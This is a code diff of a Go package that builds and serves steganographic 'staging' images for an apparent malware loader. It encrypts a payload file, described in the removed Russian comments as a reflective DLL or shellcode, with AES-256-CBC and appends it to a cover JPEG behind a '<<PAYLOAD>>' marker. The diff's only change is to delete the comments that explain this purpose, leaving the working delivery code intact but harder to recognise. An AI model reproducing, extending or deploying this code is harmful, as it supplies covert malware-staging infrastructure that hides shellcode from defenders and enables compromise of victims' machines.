@@ -1,13 +1,4 @@
-// Package stage собирает стейджинг-картинку: берёт cover-картинку,
-// AES-256-CBC шифрует полезную нагрузку (reflective.dll / shellcode),
-// кладёт {key,iv,blob} в base64-JSON и дописывает в конец картинки
-// вместе с маркером <<PAYLOAD>>.
-//
-// Формат совпадает с exe_stager (loader/exe_stager/execute/Steganography.cpp):
-//
-//	<cover bytes> <<PAYLOAD>> <base64( json{key,iv,blob} )>
-//
-// Ключ/IV — сырые байты в base64, blob — AES-256-CBC(PKCS7) в base64.
+
 package stage
 
 import (
@@ -26,7 +17,6 @@ import (
 	"server/crypto"
 )
 
-// Marker — разделитель между cover-картинкой и блобом (совпадает с лоадером).
 const Marker = "<<PAYLOAD>>"
 
 const (
@@ -40,11 +30,10 @@ var (
 	dir      = "staging"
 	cached   []byte
 	cacheOK  bool
-	cachePay time.Time // mtime payload на момент сборки
-	cacheCov time.Time // mtime cover на момент сборки
+	cachePay time.Time
+	cacheCov time.Time
 )
 
-// Init задаёт рабочую папку стейджинга и создаёт её.
 func Init(path string) error {
 	if path == "" {
 		path = "staging"
@@ -56,16 +45,12 @@ func Init(path string) error {
 	return nil
 }
 
-// Dir возвращает рабочую папку стейджинга.
 func Dir() string { return dir }
 
-// CoverPath — путь к cover-картинке.
 func CoverPath() string { return filepath.Join(dir, coverName) }
 
-// PayloadPath — путь к файлу полезной нагрузки (DLL/shellcode).
 func PayloadPath() string { return filepath.Join(dir, payloadName) }
 
-// OutputPath — путь к собранной картинке.
 func OutputPath() string { return filepath.Join(dir, outputName) }
 
 func statMod(path string) (time.Time, bool) {
@@ -76,8 +61,6 @@ func statMod(path string) (time.Time, bool) {
 	return fi.ModTime(), true
 }
 
-// NeedBuild сообщает, надо ли пересобрать картинку (изменился payload/cover
-// или кэша нет).
 func NeedBuild() bool {
 	if !cacheOK {
 		return true
@@ -93,15 +76,12 @@ func NeedBuild() bool {
 	return false
 }
 
-// Build пересобирает стейджинг-картинку и сохраняет её в OutputPath.
 func Build() ([]byte, error) {
 	mu.Lock()
 	defer mu.Unlock()
 	return buildLocked()
 }
 
-// Serve возвращает собранную картинку, пересобирая её при изменении
-// исходников. Используется HTTP-обработчиком.
 func Serve() ([]byte, error) {
 	mu.Lock()
 	defer mu.Unlock()
@@ -124,7 +104,7 @@ func buildLocked() ([]byte, error) {
 
 	coverPath := CoverPath()
 	if _, err := os.Stat(coverPath); err != nil {
-		// нет cover — генерируем дефолтную картинку, чтобы эндпоинт всегда работал
+
 		cover := generateCover()
 		if err := os.WriteFile(coverPath, cover, 0o644); err != nil {
 			return nil, fmt.Errorf("write default cover: %w", err)
@@ -136,13 +116,11 @@ func buildLocked() ([]byte, error) {
 		return nil, fmt.Errorf("read cover: %w", err)
 	}
 
-	// AES-256-CBC над полезной нагрузкой (ключ генерируется на каждую сборку)
 	enc, err := crypto.EncryptFileAES_CBC(payloadPath, 32)
 	if err != nil {
 		return nil, fmt.Errorf("encrypt payload: %w", err)
 	}
 
-	// JSON с теми же полями, что ждёт лоадер: key / iv / blob (в base64)
 	payload := map[string]string{
 		"key":  enc.Key,
 		"iv":   enc.IV,
@@ -175,7 +153,6 @@ func buildLocked() ([]byte, error) {
 	return out, nil
 }
 
-// generateCover рисует простой градиентный JPEG, если cover не задан.
 func generateCover() []byte {
 	const w, h = 320, 240
 	img := image.NewRGBA(image.Rect(0, 0, w, h))
